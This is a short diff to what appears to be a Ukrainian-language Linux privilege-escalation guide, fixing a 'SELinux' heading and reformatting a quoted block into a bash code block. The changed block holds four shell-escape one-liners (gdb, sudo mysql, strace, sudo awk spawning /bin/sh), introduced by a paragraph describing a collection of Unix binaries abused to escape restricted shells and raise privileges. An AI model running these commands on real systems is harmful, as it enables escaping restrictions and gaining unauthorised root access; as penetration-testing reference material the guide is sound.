@@ -188,7 +188,7 @@ fi
 (grep "exec-shield" /etc/sysctl.conf || echo "Not found Execshield")
 ```
 
-### SElinux
+### SELinux
 
 ```bash
  (sestatus 2>/dev/null || echo "Not found sestatus")
@@ -1664,10 +1664,12 @@ void hijack() {
 
 У проєкті зібрано легітимні функції бінарних файлів Unix, якими можна скористатися, щоб вийти з обмежених оболонок, підвищити або зберегти підвищені привілеї, передавати файли, запускати оболонки з прив’язуванням і зворотним підключенням, а також виконувати інші завдання після експлуатації.
 
-> gdb -nx -ex '!sh' -ex quit\
-> sudo mysql -e '! /bin/sh'\
-> strace -o /dev/null /bin/sh\
-> sudo awk 'BEGIN {system("/bin/sh")}
+```bash
+gdb -nx -ex '!sh' -ex quit
+sudo mysql -e '! /bin/sh'
+strace -o /dev/null /bin/sh
+sudo awk 'BEGIN {system("/bin/sh")}'
+```
 
 
 {{#ref}}
